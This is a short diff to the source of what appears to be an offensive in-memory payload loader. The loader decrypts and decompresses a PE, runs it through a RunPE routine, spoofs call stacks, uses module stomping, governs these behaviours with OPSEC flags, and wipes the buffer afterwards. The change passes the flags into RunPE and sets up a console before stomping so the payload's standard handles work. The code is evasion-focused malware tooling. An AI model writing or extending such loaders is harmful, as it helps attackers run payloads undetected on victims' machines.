@@ -356,7 +356,7 @@ static void Loader_RunPayload(LOADER_CTX* ctx) {
         void (*pPreExec)(void) = (ctx->opsecFlags & OPSEC_FLAG_NO_CALLSTACK)
                                      ? NULL : StackSpoof_Cleanup;
         DWORD runPeRes = RunPE(ctx->pDecompressedPE, ctx->origDecompSize, ctx->exportHash,
-                               ctx->exportSeed, ctx->pExportArg, pPreExec);
+                               ctx->exportSeed, ctx->pExportArg, pPreExec, ctx->opsecFlags);
 
         custom_memset(ctx->pDecompressedPE, 0, ctx->origDecompSize);
         ctx->pVirtualFree(ctx->pDecompressedPE, 0, MEM_RELEASE);
@@ -399,6 +399,12 @@ extern "C" int EntryPoint() {
     }
 
     Loader_OpsecPhase(&ctx);
+
+    /* --show-console: create the console BEFORE module stomping.  The stomped
+     * DLLs pull in the legacy msvcrt.dll, whose _ioinit binds fd 0/1/2 in DllMain
+     * — a console allocated later leaves them invalid for the payload's lifetime. */
+    if (ctx.opsecFlags & OPSEC_FLAG_SHOW_CONSOLE)
+        RunPE_SetupConsole(ctx.opsecFlags);
 
     if (!Loader_DecryptExec(&ctx))
         return (int)LOADER_EXIT(34);
